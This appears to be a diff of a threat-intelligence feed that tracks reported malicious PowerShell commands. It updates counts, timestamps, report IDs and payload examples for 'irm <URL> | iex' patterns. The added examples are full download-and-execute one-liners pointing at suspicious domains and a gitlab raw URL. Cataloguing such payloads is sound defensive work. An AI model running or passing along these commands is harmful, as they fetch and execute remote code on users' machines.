@@ -471,10 +471,10 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 35,
-    "ReportCount": 35,
+    "DistinctPayloadCount": 42,
+    "ReportCount": 42,
     "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
-    "LastSeen": "2026-12-14T11:53:41.400000+00:00",
+    "LastSeen": "2026-12-14T13:34:36.421000+00:00",
     "ReportIds": [
       "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
@@ -510,7 +510,14 @@
       "cmxj2j63305sq0omlor386fob",
       "cmxjdsy7h05wg0omlh1n8rv29",
       "cmxjlqmb806mz0omljuod1xy7",
-      "cmxn7s6ow0k2w0omlgvqpq2rk"
+      "cmxn7s6ow0k2w0omlgvqpq2rk",
+      "cmxnazk6b0nvs0omlk9nfxv6w",
+      "cmxnb03ja0nx60oml6k8yl7ny",
+      "cmxnb2yf00o0y0omlpzvtajcj",
+      "cmxnb7wed0o7x0omldprb33pg",
+      "cmxnba3sh0ob60omltlbr4uiw",
+      "cmxnbbkcv0ohg0omlxh6xwi0n",
+      "cmxnbdyrd0opa0omluu50vwsm"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -519,7 +526,14 @@
       "irm 'browse-gh-codes.beer/d7f2bee03e158876'|iex;",
       "irm 'browse-gh-codes.beer/e0c1a73f8dde3c08'|iex;",
       "irm 'browse-gh-codes.beer/f1be91a6fe5d90c2'|iex;",
+      "irm 'browser.older-codes.beer/12d7d32756f229d6'|iex;",
       "irm 'browser.older-codes.beer/156d4e1d311f10d9'|iex;",
+      "irm 'browser.older-codes.beer/6c49a7ea135ee18b'|iex;",
+      "irm 'browser.older-codes.beer/9f7b128435da6fad'|iex;",
+      "irm 'browser.older-codes.beer/a94404dec7bc940d'|iex;",
+      "irm 'browser.older-codes.beer/c55f8466c626aec8'|iex;",
+      "irm 'browser.older-codes.beer/c8034f914f90c62d'|iex;",
+      "irm 'browser.older-codes.beer/fb01f189f8fc668d'|iex;",
       "irm 'cloflare-codes.beer/004892a6fb86ea72'|iex;",
       "irm 'cloflare-codes.beer/2907132a4c3911dc'|iex;",
       "irm 'cloflare-codes.beer/2e229d5148cdda2f'|iex;",
@@ -717,9 +731,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 5,
-    "ReportCount": 56,
+    "ReportCount": 62,
     "FirstSeen": "2026-12-07T15:08:25.151000+00:00",
-    "LastSeen": "2026-12-14T12:26:44.551000+00:00",
+    "LastSeen": "2026-12-14T13:33:35.065000+00:00",
     "ReportIds": [
       "cmxdenn9z000h0omlqqwybw3a",
       "cmxdepkj8003l0omly20noegb",
@@ -776,7 +790,13 @@
       "cmxn8ivhf0l8a0omlyx0khfmr",
       "cmxn8k5ap0ldx0omlazio98sv",
       "cmxn8rrmh0lpi0omlnxak9ngw",
-      "cmxn8yoyu0m2f0omlhspyafa1"
+      "cmxn8yoyu0m2f0omlhspyafa1",
+      "cmxnatu1y0npi0omll149mjgn",
+      "cmxnavzj30nsr0oml3oulyor5",
+      "cmxnaw39t0nsw0oml6igr03a8",
+      "cmxnbbhps0ogd0omlqbf5jny9",
+      "cmxnbcf4e0okt0oml2npmhx39",
+      "cmxnbcnfd0olz0oml76rngvr2"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/ImmOdest-56ZF6F/b53d418e-edd8-4ba0-8323-66c09d3634fe/-/raw/main/701-c6116c93b4f3 | IEX",
